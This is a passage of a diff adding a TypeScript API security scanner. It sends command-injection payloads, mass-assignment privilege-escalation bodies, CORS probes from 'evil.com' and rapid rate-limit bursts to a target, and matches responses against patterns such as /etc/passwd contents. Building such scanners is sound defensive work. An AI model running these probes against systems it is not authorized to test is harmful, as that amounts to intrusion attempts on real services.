+   880→              method: 'GET',
+   881→              severity: 'high',
+   882→              evidence: {
+   883→                requestUrl: xssUrl,
+   884→                requestHeaders: authHeaders,
+   885→                responseStatus: response.status,
+   886→                responseBody: body.substring(0, 500),
+   887→                responseTime,
+   888→                payload: payload.substring(0, 100),
+   889→                reflectionType: isReflected ? 'full-reflection' : 'partial-reflection'
+   890→              },
+   891→              description: 'Cross-Site Scripting (XSS) vulnerability detected. User input is reflected in response without proper encoding/sanitization.',
+   892→              remediation: 'Encode all output before rendering. Implement Content-Security-Policy headers. Validate and sanitize all user input using established libraries.',
+   893→              owaspCategory: 'API08:2023 - Security Misconfiguration',
+   894→              cvssScore: 7.5
+   895→            });
+   896→            break; // One XSS finding per endpoint is sufficient
+   897→          }
+   898→
+   899→          await delay(50);
+   900→        } catch (error) {
+   901→          // Request failed
+   902→        }
+   903→      }
+   904→    }
+   905→
+   906→    // ================================================================
+   907→    // Command Injection Tests
+   908→    // ================================================================
+   909→    console.log(`[Injection Test] Running command injection tests on ${endpoint}`);
+   910→
+   911→    for (const payload of COMMAND_INJECTION_PAYLOADS.slice(0, 5)) {
+   912→      if (requestsMade >= maxRequests) break;
+   913→
+   914→      const cmdInjectUrl = `${baseEndpointUrl}?file=${encodeURIComponent(payload)}&path=${encodeURIComponent(payload)}&cmd=${encodeURIComponent(payload)}`;
+   915→
+   916→      try {
+   917→        const start = Date.now();
+   918→        const { response, body, responseTimeMs } = await makeHttpRequest(cmdInjectUrl, {
+   919→          method: 'GET',
+   920→          headers: {
+   921→            'User-Agent': 'APISecurityScanner/2.0',
+   922→            'Accept': 'text/plain,application/json,*/*',
+   923→            ...authHeaders
+   924→          },
+   925→          timeout: 8000 // Longer timeout for command execution
+   926→        });
+   927→        requestsMade++;
+   928→        const responseTime = Date.now() - start;
+   929→
+   930→        // Command injection indicators
+   931→        const cmdPatterns = [
+   932→          /root:.*:0:0/,           // /etc/passwd content
+   933→          /bin\/bash/,
+   934→          /bin\/sh/,
+   935→          /uid=\d+.*gid=\d+/,      // whoami/id output
+   936→          /total \d+/,             // ls output
+   937→          /drwxr-xr-x/,            // ls -la output
+   938→          /file.*\.txt/,           // cat file listing
+   939→          /Documents|Downloads|Desktop/  // home directory listing
+   940→        ];
+   941→
+   942→        const isCommandInjected = cmdPatterns.some(p => p.test(body));
+   943→
+   944→        // Time-based detection for commands like sleep
+   945→        const isTimeBased = responseTimeMs > 4000 && (payload.includes('sleep') || payload.includes('ping'));
+   946→
+   947→        if (isCommandInjected || isTimeBased) {
+   948→          results.push({
+   949→            vulnerabilityType: 'command-injection',
+   950→            endpoint,
+   951→            method: 'GET',
+   952→            severity: 'critical',
+   953→            evidence: {
+   954→              requestUrl: cmdInjectUrl,
+   955→              requestHeaders: authHeaders,
+   956→              responseStatus: response.status,
+   957→              responseBody: body.substring(0, 500),
+   958→              responseTime,
+   959→              payload: payload.substring(0, 50),
+   960→              detectionType: isTimeBased ? 'time-based' : 'output-based'
+   961→            },
+   962→            description: 'Operating system command injection vulnerability detected. User input is passed to system shell without proper sanitization.',
+   963→            remediation: 'Never pass user input directly to shell commands. Use safe APIs/libraries instead of system calls. Implement allowlists for acceptable input.',
+   964→            owaspCategory: 'API08:2023 - Security Misconfiguration',
+   965→            cvssScore: 10.0
+   966→          });
+   967→          break;
+   968→        }
+   969→
+   970→        await delay(50);
+   971→      } catch (error) {
+   972→        // Request failed
+   973→      }
+   974→    }
+   975→  }
+   976→
+   977→  console.log(`[Injection Test] Found ${results.length} injection vulnerabilities`);
+   978→  return results;
+   979→}
+   980→
+   981→// ============================================================================
+   982→// Mass Assignment Testing Implementation
+   983→// ============================================================================
+   984→
+   985→async function testMassAssignment(
+   986→  baseUrl: string,
+   987→  endpoints: string[],
+   988→  authHeaders: Record<string, string>,
+   989→  maxRequests: number = 20
+   990→): Promise<APIScanResult[]> {
+   991→  const results: APIScanResult[] = [];
+   992→  const cleanBaseUrl = baseUrl.replace(/\/$/, '');
+   993→  let requestsMade = 0;
+   994→
+   995→  const testEndpoints = endpoints.length > 0 ? endpoints : ['/api/users', '/api/profile', '/users', '/api/accounts'];
+   996→
+   997→  console.log(`[Mass Assignment Test] Testing ${testEndpoints.length} endpoints`);
+   998→
+   999→  for (const endpoint of testEndpoints) {
+  1000→    if (requestsMade >= maxRequests) break;
+  1001→
+  1002→    const testUrl = `${cleanBaseUrl}${endpoint}`;
+  1003→
+  1004→    for (const payload of MASS_ASSIGNMENT_PAYLOADS) {
+  1005→      if (requestsMade >= maxRequests) break;
+  1006→
+  1007→      // Test with PUT method (update)
+  1008→      try {
+  1009→        const start = Date.now();
+  1010→        const { response, body, responseTimeMs } = await makeHttpRequest(testUrl, {
+  1011→          method: 'PUT',
+  1012→          headers: {
+  1013→            'User-Agent': 'APISecurityScanner/2.0',
+  1014→            'Accept': 'application/json',
+  1015→            'Content-Type': 'application/json',
+  1016→            ...authHeaders
+  1017→          },
+  1018→          body: JSON.stringify(payload),
+  1019→          timeout: 5000
+  1020→        });
+  1021→        requestsMade++;
+  1022→        const responseTime = Date.now() - start;
+  1023→
+  1024→        // Check if mass assignment was successful
+  1025→        if ([200, 201, 204].includes(response.status)) {
+  1026→          const responseBody = body.toLowerCase();
+  1027→          
+  1028→          // Look for signs that privileged fields were accepted
+  1029→          const acceptedPrivilegedFields = [];
+  1030→          
+  1031→          if (responseBody.includes('admin')) acceptedPrivilegedFields.push('role/admin');
+  1032→          if (responseBody.includes('isadmin') || responseBody.includes('is_admin')) acceptedPrivilegedFields.push('isAdmin');
+  1033→          if (responseBody.includes('verified')) acceptedPrivilegedFields.push('verified');
+  1034→          if (responseBody.includes('credit') || responseBody.includes('balance')) acceptedPrivilegedFields.push('credits/balance');
+  1035→          if (responseBody.includes('permission')) acceptedPrivilegedFields.push('permissions');
+  1036→          if (responseBody.includes('superuser')) acceptedPrivilegedFields.push('superuser');
+  1037→          if (responseBody.includes('99999') || responseBody.includes('999999')) acceptedPrivilegedFields.push('manipulated-values');
+  1038→
+  1039→          if (acceptedPrivilegedFields.length > 0) {
+  1040→            results.push({
+  1041→              vulnerabilityType: 'mass-assignment',
+  1042→              endpoint,
+  1043→              method: 'PUT',
+  1044→              severity: acceptedPrivilegedFields.includes('role/admin') || acceptedPrivilegedFields.includes('isAdmin') ? 'critical' : 'high',
+  1045→              evidence: {
+  1046→                requestUrl: testUrl,
+  1047→                requestHeaders: { ...authHeaders, 'Content-Type': 'application/json' },
+  1048→                requestBody: JSON.stringify(payload),
+  1049→                responseStatus: response.status,
+  1050→                responseBody: body.substring(0, 500),
+  1051→                responseTime,
+  1052→                acceptedFields: acceptedPrivilegedFields
+  1053→              },
+  1054→              description: `Mass assignment vulnerability detected. API accepts arbitrary object properties including privileged fields: ${acceptedPrivilegedFields.join(', ')}`,
+  1055→              remediation: 'Use explicit allowlists for fields that can be set via API. Implement DTOs/schema validation. Reject unknown properties. Use libraries that support field filtering.',
+  1056→              owaspCategory: 'API03:2023 - Excessive Data Exposure',
+  1057→              cvssScore: acceptedPrivilegedFields.includes('role/admin') ? 8.5 : 7.0
+  1058→            });
+  1059→          }
+  1060→        }
+  1061→
+  1062→        await delay(50);
+  1063→      } catch (error) {
+  1064→        // PUT failed, try PATCH
+  1065→      }
+  1066→
+  1067→      if (requestsMade >= maxRequests) break;
+  1068→
+  1069→      // Test with PATCH method (partial update)
+  1070→      try {
+  1071→        const start = Date.now();
+  1072→        const { response, body, responseTimeMs } = await makeHttpRequest(testUrl, {
+  1073→          method: 'PATCH',
+  1074→          headers: {
+  1075→            'User-Agent': 'APISecurityScanner/2.0',
+  1076→            'Accept': 'application/json',
+  1077→            'Content-Type': 'application/json',
+  1078→            ...authHeaders
+  1079→          },
+  1080→          body: JSON.stringify(payload),
+  1081→          timeout: 5000
+  1082→        });
+  1083→        requestsMade++;
+  1084→        const responseTime = Date.now() - start;
+  1085→
+  1086→        if ([200, 201, 204].includes(response.status)) {
+  1087→          const responseBody = body.toLowerCase();
+  1088→          
+  1089→          if (responseBody.includes('admin') || responseBody.includes('isadmin') || 
+  1090→              responseBody.includes('verified') || responseBody.includes('credit')) {
+  1091→            // Avoid duplicate findings
+  1092→            if (!results.find(r => r.endpoint === endpoint && r.method === 'PATCH')) {
+  1093→              results.push({
+  1094→                vulnerabilityType: 'mass-assignment-patch',
+  1095→                endpoint,
+  1096→                method: 'PATCH',
+  1097→                severity: 'high',
+  1098→                evidence: {
+  1099→                  requestUrl: testUrl,
+  1100→                  requestHeaders: { ...authHeaders, 'Content-Type': 'application/json' },
+  1101→                  requestBody: JSON.stringify(payload),
+  1102→                  responseStatus: response.status,
+  1103→                  responseBody: body.substring(0, 500),
+  1104→                  responseTime
+  1105→                },
+  1106→                description: 'Mass assignment via PATCH detected. API accepts arbitrary properties in partial updates.',
+  1107→                remediation: 'Implement field-level authorization for PATCH operations. Use explicit allowlists.',
+  1108→                owaspCategory: 'API03:2023 - Excessive Data Exposure',
+  1109→                cvssScore: 7.0
+  1110→              });
+  1111→            }
+  1112→          }
+  1113→        }
+  1114→
+  1115→        await delay(50);
+  1116→      } catch (error) {
+  1117→        // PATCH failed
+  1118→      }
+  1119→
+  1120→      if (requestsMade >= maxRequests) break;
+  1121→
+  1122→      // Test with POST method (create)
+  1123→      try {
+  1124→        const postUrl = testUrl.endsWith('/') ? testUrl.slice(0, -1) : testUrl;
+  1125→        const start = Date.now();
+  1126→        const { response, body, responseTimeMs } = await makeHttpRequest(postUrl, {
+  1127→          method: 'POST',
+  1128→          headers: {
+  1129→            'User-Agent': 'APISecurityScanner/2.0',
+  1130→            'Accept': 'application/json',
+  1131→            'Content-Type': 'application/json',
+  1132→            ...authHeaders
+  1133→          },
+  1134→          body: JSON.stringify({
+  1135→            ...payload,
+  1136→            email: `test_${Date.now()}@test.com`, // Unique email to avoid conflicts
+  1137→            username: `testuser_${Date.now()}`
+  1138→          }),
+  1139→          timeout: 5000
+  1140→        });
+  1141→        requestsMade++;
+  1142→        const responseTime = Date.now() - start;
+  1143→
+  1144→        if ([200, 201].includes(response.status)) {
+  1145→          const responseBody = body.toLowerCase();
+  1146→          
+  1147→          if ((responseBody.includes('admin') || responseBody.includes('isadmin')) && 
+  1148→              !results.find(r => r.endpoint === endpoint && r.evidence.requestBody?.includes('isAdmin'))) {
+  1149→            results.push({
+  1150→              vulnerabilityType: 'mass-assignment-create',
+  1151→              endpoint,
+  1152→              method: 'POST',
+  1153→              severity: 'critical',
+  1154→              evidence: {
+  1155→                requestUrl: postUrl,
+  1156→                requestHeaders: { ...authHeaders, 'Content-Type': 'application/json' },
+  1157→                requestBody: JSON.stringify({ ...payload, email: '[REDACTED]', username: '[REDACTED]' }),
+  1158→                responseStatus: response.status,
+  1159→                responseBody: body.substring(0, 500),
+  1160→                responseTime
+  1161→              },
+  1162→              description: 'Critical mass assignment during resource creation! Admin privileges can be set when creating new resources.',
+  1163→              remediation: 'NEVER accept isAdmin, role, or privilege fields from user input during creation. Set these values server-side only based on business rules.',
+  1164→              owaspCategory: 'API03:2023 - Excessive Data Exposure',
+  1165→              cvssScore: 9.5
+  1166→            });
+  1167→          }
+  1168→        }
+  1169→
+  1170→        await delay(50);
+  1171→      } catch (error) {
+  1172→        // POST failed
+  1173→      }
+  1174→    }
+  1175→  }
+  1176→
+  1177→  console.log(`[Mass Assignment Test] Found ${results.length} mass assignment vulnerabilities`);
+  1178→  return results;
+  1179→}
+  1180→
+  1181→// ============================================================================
+  1182→// CORS Misconfiguration Testing Implementation
+  1183→// ============================================================================
+  1184→
+  1185→async function testCORS(targetUrl: string, maxRequests: number = 15): Promise<APIScanResult[]> {
+  1186→  const results: APIScanResult[] = [];
+  1187→  let requestsMade = 0;
+  1188→
+  1189→  console.log(`[CORS Test] Testing CORS configuration for: ${targetUrl}`);
+  1190→
+  1191→  const cleanUrl = targetUrl.replace(/\/$/, '');
+  1192→
+  1193→  for (const origin of CORS_TEST_ORIGINS) {
+  1194→    if (requestsMade >= maxRequests) break;
+  1195→
+  1196→    try {
+  1197→      const start = Date.now();
+  1198→      const controller = new AbortController();
+  1199→      const timeoutId = setTimeout(() => controller.abort(), 5000);
+  1200→      
+  1201→      const response = await fetch(cleanUrl, {
+  1202→        method: 'GET',
+  1203→        headers: {
+  1204→          'Origin': origin,
+  1205→          'Access-Control-Request-Method': 'GET',
+  1206→          'Access-Control-Request-Headers': 'authorization,content-type',
+  1207→          'User-Agent': 'APISecurityScanner/2.0'
+  1208→        },
+  1209→        signal: controller.signal
+  1210→      });
+  1211→      clearTimeout(timeoutId);
+  1212→      requestsMade++;
+  1213→      const responseTime = Date.now() - start;
+  1214→
+  1215→      const acao = response.headers.get('Access-Control-Allow-Origin');
+  1216→      const acac = response.headers.get('Access-Control-Allow-Credentials');
+  1217→      const acam = response.headers.get('Access-Control-Allow-Methods');
+  1218→      const acah = response.headers.get('Access-Control-Allow-Headers');
+  1219→
+  1220→      // VULNERABILITY: Reflects arbitrary origin
+  1221→      if (acao === origin) {
+  1222→        const severity = acac === 'true' ? 'medium' : 'low';
+  1223→        
+  1224→        results.push({
+  1225→          vulnerabilityType: 'cors-arbitrary-origin',
+  1226→          endpoint: cleanUrl,
+  1227→          method: 'GET',
+  1228→          severity,
+  1229→          evidence: {
+  1230→            requestUrl: cleanUrl,
+  1231→            requestHeaders: { Origin: origin },
+  1232→            responseStatus: response.status,
+  1233→            responseBody: '',
+  1234→            responseTime,
+  1235→            allowOrigin: acao,
+  1236→            allowCredentials: acac || 'not set',
+  1237→            allowMethods: acam || 'not set',
+  1238→            testedOrigin: origin
+  1239→          },
+  1240→          description: `CORS misconfiguration: Server reflects arbitrary Origin header value "${origin}". This allows any website to make cross-origin requests to this API.`,
+  1241→          remediation: 'Configure CORS to only allow trusted origins. Use an explicit allowlist instead of reflecting the Origin header.',
+  1242→          owaspCategory: 'API05:2023 - Broken Function Level Authorization',
+  1243→          cvssScore: acac === 'true' ? 6.5 : 4.0
+  1244→        });
+  1245→
+  1246→        // If credentials are allowed with arbitrary origin, it's more severe
+  1247→        if (acac === 'true') {
+  1248→          results.push({
+  1249→            vulnerabilityType: 'cors-credentials-arbitrary-origin',
+  1250→            endpoint: cleanUrl,
+  1251→            method: 'GET',
+  1252→            severity: 'medium',
+  1253→            evidence: {
+  1254→              requestUrl: cleanUrl,
+  1255→              requestHeaders: { Origin: origin },
+  1256→              responseStatus: response.status,
+  1257→              responseBody: '',
+  1258→              responseTime,
+  1259→              allowOrigin: acao,
+  1260→              allowCredentials: acac,
+  1261→              issue: 'Credentials allowed with arbitrary origin'
+  1262→            },
+  1263→            description: 'CRITICAL: CORS allows credentials (cookies, authorization headers) with arbitrary origins. This enables credential theft via cross-origin attacks.',
+  1264→            remediation: 'NEVER combine Access-Control-Allow-Credentials: true with wildcard or reflected origins. Use specific trusted origins only.',
+  1265→            owaspCategory: 'API05:2023 - Broken Function Level Authorization',
+  1266→            cvssScore: 7.5
+  1267→          });
+  1268→        }
+  1269→      }
+  1270→
+  1271→      // VULNERABILITY: Wildcard origin with credentials
+  1272→      if (acao === '*' && acac === 'true') {
+  1273→        results.push({
+  1274→          vulnerabilityType: 'cors-wildcard-with-credentials',
+  1275→          endpoint: cleanUrl,
+  1276→          method: 'GET',
+  1277→          severity: 'medium',
+  1278→          evidence: {
+  1279→            requestUrl: cleanUrl,
+  1280→            requestHeaders: { Origin: origin },
+  1281→            responseStatus: response.status,
+  1282→            responseBody: '',
+  1283→            responseTime,
+  1284→            allowOrigin: acao,
+  1285→            allowCredentials: acac
+  1286→          },
+  1287→          description: 'CORS configuration allows wildcard origin (*) with credentials. Browsers will block this, but it indicates misconfiguration.',
+  1288→          remediation: 'Remove Access-Control-Allow-Credentials: true when using wildcard origin, or specify exact allowed origins.',
+  1289→          owaspCategory: 'API05:2023 - Broken Function Level Authorization',
+  1290→          cvssScore: 4.0
+  1291→        });
+  1292→      }
+  1293→
+  1294→      // VULNERABILITY: Null origin allowed (useful for sandboxed content attacks)
+  1295→      if (acao === 'null') {
+  1296→        results.push({
+  1297→          vulnerabilityType: 'cors-null-origin',
+  1298→          endpoint: cleanUrl,
+  1299→          method: 'GET',
+  1300→          severity: 'low',
+  1301→          evidence: {
+  1302→            requestUrl: cleanUrl,
+  1303→            requestHeaders: { Origin: 'null' },
+  1304→            responseStatus: response.status,
+  1305→            responseBody: '',
+  1306→            responseTime,
+  1307→            allowOrigin: acao
+  1308→          },
+  1309→          description: 'CORS allows "null" origin. This can be exploited from sandboxed iframes or local files.',
+  1310→          remediation: 'Do not include "null" in your list of allowed origins unless specifically required.',
+  1311→          owaspCategory: 'API05:2023 - Broken Function Level Authorization',
+  1312→          cvssScore: 3.0
+  1313→        });
+  1314→      }
+  1315→
+  1316→      // INFO: Exposes too many methods
+  1317→      if (acam && ['PUT', 'DELETE', 'PATCH'].some(m => acam.toUpperCase().includes(m))) {
+  1318→        results.push({
+  1319→          vulnerabilityType: 'cors-permissive-methods',
+  1320→          endpoint: cleanUrl,
+  1321→          method: 'GET',
+  1322→          severity: 'info' as 'low',
+  1323→          evidence: {
+  1324→            requestUrl: cleanUrl,
+  1325→            requestHeaders: { Origin: origin },
+  1326→            responseStatus: response.status,
+  1327→            responseBody: '',
+  1328→            responseTime,
+  1329→            allowMethods: acam
+  1330→          },
+  1331→          description: `CORS exposes dangerous methods: ${acam}. Consider restricting to only necessary methods.`,
+  1332→          remediation: 'Limit Access-Control-Allow-Methods to only those actually needed (typically GET, POST, OPTIONS).',
+  1333→          owaspCategory: 'API05:2023 - Broken Function Level Authorization'
+  1334→        });
+  1335→      }
+  1336→
+  1337→      await delay(50);
+  1338→    } catch (error) {
+  1339→      console.log(`[CORS Test] Failed for origin ${origin}: ${error instanceof Error ? error.message : 'Unknown error'}`);
+  1340→    }
+  1341→  }
+  1342→
+  1343→  // Test preflight request handling
+  1344→  try {
+  1345→    if (requestsMade < maxRequests) {
+  1346→      const start = Date.now();
+  1347→      const controller = new AbortController();
+  1348→      const timeoutId = setTimeout(() => controller.abort(), 5000);
+  1349→      
+  1350→      const preflightResponse = await fetch(cleanUrl, {
+  1351→        method: 'OPTIONS',
+  1352→        headers: {
+  1353→          'Origin': 'https://evil.com',
+  1354→          'Access-Control-Request-Method': 'DELETE',
+  1355→          'Access-Control-Request-Headers': 'authorization,x-custom-header',
+  1356→          'User-Agent': 'APISecurityScanner/2.0'
+  1357→        },
+  1358→        signal: controller.signal
+  1359→      });
+  1360→      clearTimeout(timeoutId);
+  1361→      requestsMade++;
+  1362→      const responseTime = Date.now() - start;
+  1363→
+  1364→      const acao = preflightResponse.headers.get('Access-Control-Allow-Origin');
+  1365→      const acam = preflightResponse.headers.get('Access-Control-Allow-Methods');
+  1366→
+  1367→      if (acao === 'https://evil.com' && acam?.toUpperCase().includes('DELETE')) {
+  1368→        results.push({
+  1369→          vulnerabilityType: 'cors-preflight-dangerous-methods',
+  1370→          endpoint: cleanUrl,
+  1371→          method: 'OPTIONS',
+  1372→          severity: 'medium',
+  1373→          evidence: {
+  1374→            requestUrl: cleanUrl,
+  1375→            requestHeaders: { Origin: 'https://evil.com', 'Access-Control-Request-Method': 'DELETE' },
+  1376→            responseStatus: preflightResponse.status,
+  1377→            responseBody: '',
+  1378→            responseTime,
+  1379→            allowOrigin: acao,
+  1380→            allowMethods: acam
+  1381→          },
+  1382→          description: 'CORS preflight allows DELETE method from untrusted origin. This could allow cross-origin deletion of resources.',
+  1383→          remediation: 'Restrict which methods are allowed via CORS preflight. Do not allow destructive methods from untrusted origins.',
+  1384→          owaspCategory: 'API05:2023 - Broken Function Level Authorization',
+  1385→          cvssScore: 6.0
+  1386→        });
+  1387→      }
+  1388→    }
+  1389→  } catch (error) {
+  1390→    console.log('[CORS Test] Preflight test failed');
+  1391→  }
+  1392→
+  1393→  console.log(`[CORS Test] Found ${results.length} CORS misconfigurations`);
+  1394→  return results;
+  1395→}
+  1396→
+  1397→// ============================================================================
+  1398→// Security Headers Analysis
+  1399→// ============================================================================
+  1400→
+  1401→async function analyzeSecurityHeaders(baseUrl: string): Promise<{ findings: APIScanResult[]; headers: Record<string, string> }> {
+  1402→  const findings: APIScanResult[] = [];
+  1403→  const cleanUrl = baseUrl.replace(/\/$/, '');
+  1404→
+  1405→  console.log(`[Security Headers] Analyzing headers for: ${baseUrl}`);
+  1406→
+  1407→  try {
+  1408→    const { response, body, responseTimeMs } = await makeHttpRequest(cleanUrl, {
+  1409→      method: 'GET',
+  1410→      headers: { 'User-Agent': 'APISecurityScanner/2.0' },
+  1411→      timeout: 10000
+  1412→    });
+  1413→
+  1414→    const headers: Record<string, string> = {};
+  1415→    response.headers.forEach((value, key) => {
+  1416→      headers[key] = value;
+  1417→    });
+  1418→
+  1419→    // Critical security headers to check
+  1420→    const securityHeaderChecks = [
+  1421→      { 
+  1422→        header: 'strict-transport-security', 
+  1423→        name: 'HSTS', 
+  1424→        severity: 'high' as const,
+  1425→        description: 'HTTP Strict Transport Security (HSTS) not enabled. Browser may fall back to insecure HTTP.',
+  1426→        remediation: 'Add Strict-Transport-Security header with max-age of at least 31536000 seconds (1 year) and includeSubDomains.'
+  1427→      },
+  1428→      { 
+  1429→        header: 'content-security-policy', 
+  1430→        name: 'CSP', 
+  1431→        severity: 'high' as const,
+  1432→        description: 'Content Security Policy (CSP) not configured. This increases risk of XSS attacks.',
+  1433→        remediation: 'Implement Content-Security-Policy header to restrict sources of executable scripts and other content.'
+  1434→      },
+  1435→      { 
+  1436→        header: 'x-content-type-options', 
+  1437→        name: 'X-Content-Type-Options', 
+  1438→        severity: 'medium' as const,
+  1439→        description: 'X-Content-Type-Options header missing. MIME sniffing may be enabled.',
+  1440→        remediation: 'Add X-Content-Type-Options: nosniff header to prevent MIME type sniffing.'
+  1441→      },
+  1442→      { 
+  1443→        header: 'x-frame-options', 
+  1444→        name: 'X-Frame-Options', 
+  1445→        severity: 'medium' as const,
+  1446→        description: 'X-Frame-Options header missing. Page may be vulnerable to clickjacking attacks.',
+  1447→        remediation: 'Add X-Frame-Options: DENY or SAMEORIGIN header to prevent clickjacking.'
+  1448→      },
+  1449→      { 
+  1450→        header: 'x-xss-protection', 
+  1451→        name: 'X-XSS-Protection', 
+  1452→        severity: 'low' as const,
+  1453→        description: 'X-XSS-Protection header not set. Legacy browser XSS filter may not be enabled.',
+  1454→        remediation: 'Consider adding X-XSS-Protection: 1; mode=block for legacy browser protection (note: modern browsers use CSP instead).'
+  1455→      },
+  1456→      { 
+  1457→        header: 'referrer-policy', 
+  1458→        name: 'Referrer-Policy', 
+  1459→        severity: 'low' as const,
+  1460→        description: 'Referrer-Policy header not set. Full URLs may be leaked in Referer header.',
+  1461→        remediation: 'Add Referrer-Policy header with appropriate value (strict-origin-when-cross-origin recommended).'
+  1462→      },
+  1463→      { 
+  1464→        header: 'permissions-policy', 
+  1465→        name: 'Permissions-Policy', 
+  1466→        severity: 'low' as const,
+  1467→        description: 'Permissions-Policy (formerly Feature-Policy) not configured. Browser features may be over-permissive.',
+  1468→        remediation: 'Add Permissions-Policy header to restrict browser features like camera, microphone, geolocation.'
+  1469→      },
+  1470→      { 
+  1471→        header: 'cache-control', 
+  1472→        name: 'Cache-Control (for sensitive)', 
+  1473→        severity: 'low' as const,
+  1474→        description: 'Cache-Control header may not properly restrict caching of sensitive data.',
+  1475→        remediation: 'Ensure Cache-Control: no-store, no-cache, must-revalidate for sensitive endpoints.',
+  1476→        conditional: () => {
+  1477→          const cc = headers['cache-control'] || '';
+  1478→          return !cc.includes('no-store') && response.status === 200;
+  1479→        }
+  1480→      }
+  1481→    ];
+  1482→
+  1483→    for (const check of securityHeaderChecks) {
+  1484→      const headerValue = headers[check.header];
+  1485→      const shouldReport = check.conditional ? check.conditional() : !headerValue;
+  1486→
+  1487→      if (shouldReport) {
+  1488→        findings.push({
+  1489→          vulnerabilityType: 'missing-security-header',
+  1490→          endpoint: cleanUrl,
+  1491→          method: 'GET',
+  1492→          severity: check.severity,
+  1493→          evidence: {
+  1494→            requestUrl: cleanUrl,
+  1495→            requestHeaders: {},
+  1496→            responseStatus: response.status,
+  1497→            responseBody: '',
+  1498→            responseTime: responseTimeMs,
+  1499→            missingHeader: check.header,
+  1500→            currentValue: headerValue || 'NOT SET'
+  1501→          },
+  1502→          description: check.description,
+  1503→          remediation: check.remediation,
+  1504→          owaspCategory: 'API08:2023 - Security Misconfiguration'
+  1505→        });
+  1506→      }
+  1507→    }
+  1508→
+  1509→    // Check for information disclosure in headers
+  1510→    const infoDisclosureHeaders = [
+  1511→      { header: 'server', pattern: /^$/ },
+  1512→      { header: 'x-powered-by', pattern: /^$/ },
+  1513→      { header: 'x-aspnet-version', pattern: /.*/ },
+  1514→      { header: 'x-runtime', pattern: /.*/ },
+  1515→      { header: 'x-version', pattern: /.*/ }
+  1516→    ];
+  1517→
+  1518→    for (const infoHeader of infoDisclosureHeaders) {
+  1519→      const value = headers[infoHeader.header];
+  1520→      if (value && value.trim() !== '') {
+  1521→        findings.push({
+  1522→          vulnerabilityType: 'information-disclosure-header',
+  1523→          endpoint: cleanUrl,
+  1524→          method: 'GET',
+  1525→          severity: 'low',
+  1526→          evidence: {
+  1527→            requestUrl: cleanUrl,
+  1528→            requestHeaders: {},
+  1529→            responseStatus: response.status,
+  1530→            responseBody: '',
+  1531→            responseTime: responseTimeMs,
+  1532→            disclosedHeader: infoHeader.header,
+  1533→            disclosedValue: value
+  1534→          },
+  1535→          description: `Server discloses technology information via ${infoHeader.header} header: ${value}`,
+  1536→          remediation: `Remove or sanitize the ${infoHeader.header} header to prevent technology fingerprinting.`,
+  1537→          owaspCategory: 'API07:2023 - Identification and Authentication Failures'
+  1538→        });
+  1539→      }
+  1540→    }
+  1541→
+  1542→    return { findings, headers };
+  1543→  } catch (error) {
+  1544→    console.log(`[Security Headers] Analysis failed: ${error instanceof Error ? error.message : 'Unknown error'}`);
+  1545→    return { findings, headers: {} };
+  1546→  }
+  1547→}
+  1548→
+  1549→// ============================================================================
+  1550→// Rate Limiting Detection
+  1551→// ============================================================================
+  1552→
+  1553→async function detectRateLimiting(
+  1554→  baseUrl: string,
+  1555→  endpoint: string,
+  1556→  authHeaders: Record<string, string>
+  1557→): Promise<APIScanResult | null> {
+  1558→  const cleanUrl = baseUrl.replace(/\/$/, '');
+  1559→  const testUrl = `${cleanUrl}${endpoint}`;
+  1560→  
+  1561→  console.log(`[Rate Limit Test] Testing rate limiting on: ${testUrl}`);
+  1562→
+  1563→  const rapidRequests = 25;
+  1564→  const responses: Array<{ status: number; time: number }> = [];
+  1565→
+  1566→  for (let i = 0; i < rapidRequests; i++) {
+  1567→    try {
+  1568→      const start = Date.now();
+  1569→      const { response } = await makeHttpRequest(testUrl, {
+  1570→        method: 'GET',
+  1571→        headers: {
+  1572→          'User-Agent': 'APISecurityScanner/2.0',
+  1573→          ...authHeaders
+  1574→        },
+  1575→        timeout: 3000
+  1576→      });
+  1577→      responses.push({ status: response.status, time: Date.now() - start });
+  1578→    } catch {
+  1579→      responses.push({ status: 0, time: 0 });
+  1580→    }
+  1581→  }
+  1582→
+  1583→  const status429 = responses.filter(r => r.status === 429).length;
+  1584→  const status200 = responses.filter(r => r.status === 200).length;
+  1585→  const hasRateLimiting = status429 > 0;
+  1586→
+  1587→  if (!hasRateLimiting && status200 > 20) {
+  1588→    return {
+  1589→      vulnerabilityType: 'missing-rate-limiting',
+  1590→      endpoint,
+  1591→      method: 'GET',
+  1592→      severity: 'medium',
+  1593→      evidence: {
+  1594→        requestUrl: testUrl,
+  1595→        requestHeaders: authHeaders,
+  1596→        responseStatus: 200,
+  1597→        responseBody: '',
+  1598→        responseTime: 0,
+  1599→        totalRequests: rapidRequests,
+  1600→        successfulRequests: status200,
+  1601→        rateLimitedRequests: status429
+  1602→      },
+  1603→      description: `No rate limiting detected after ${rapidRequests} rapid requests. The API accepted ${status200} successful requests without throttling.`,
+  1604→      remediation: 'Implement rate limiting to prevent brute force attacks, DoS, and abuse. Consider both IP-based and user-based limits. Use standard rate limit headers (X-RateLimit-*).',
+  1605→      owaspCategory: 'API04:2023 - Unrestricted Resource Consumption',
+  1606→      cvssScore: 5.3
+  1607→    };
+  1608→  } else if (hasRateLimiting) {
+  1609→    // Return info about rate limiting being present (positive finding)
+  1610→    const thresholdIndex = responses.findIndex(r => r.status === 429);
+  1611→    return {
+  1612→      vulnerabilityType: 'rate-limiting-detected',
+  1613→      endpoint,
+  1614→      method: 'GET',
+  1615→      severity: 'low',
+  1616→      evidence: {
+  1617→        requestUrl: testUrl,
+  1618→        requestHeaders: authHeaders,
+  1619→        responseStatus: 429,
+  1620→        responseBody: '',
+  1621→        responseTime: 0,
+  1622→        totalRequests: rapidRequests,
+  1623→        successfulRequests: status200,
+  1624→        rateLimitedRequests: status429,
+  1625→        approximateThreshold: thresholdIndex > 0 ? thresholdIndex : rapidRequests
+  1626→      },
+  1627→      description: `Rate limiting is active. Got ${status429} rate limit responses out of ${rapidRequests} requests. Threshold appears to be around ${thresholdIndex || 'unknown'} requests.`,
+  1628→      remediation: 'Rate limiting is properly configured. Ensure limits are appropriate for your use case.',
+  1629→      owaspCategory: 'API04:2023 - Unrestricted Resource Consumption'
+  1630→    };
+  1631→  }
+  1632→
+  1633→  return null;
+  1634→}
+  1635→
+  1636→// ============================================================================
+  1637→// Target Information Gathering
+  1638→// ============================================================================
+  1639→
+  1640→async function gatherTargetInfo(url: string): Promise<TargetInfo> {
+  1641→  const cleanUrl = url.replace(/\/$/, '');
+  1642→  const hasHttps = cleanUrl.startsWith('https://');
+  1643→
+  1644→  try {
+  1645→    const { response, body } = await makeHttpRequest(cleanUrl, {
+  1646→      method: 'GET',
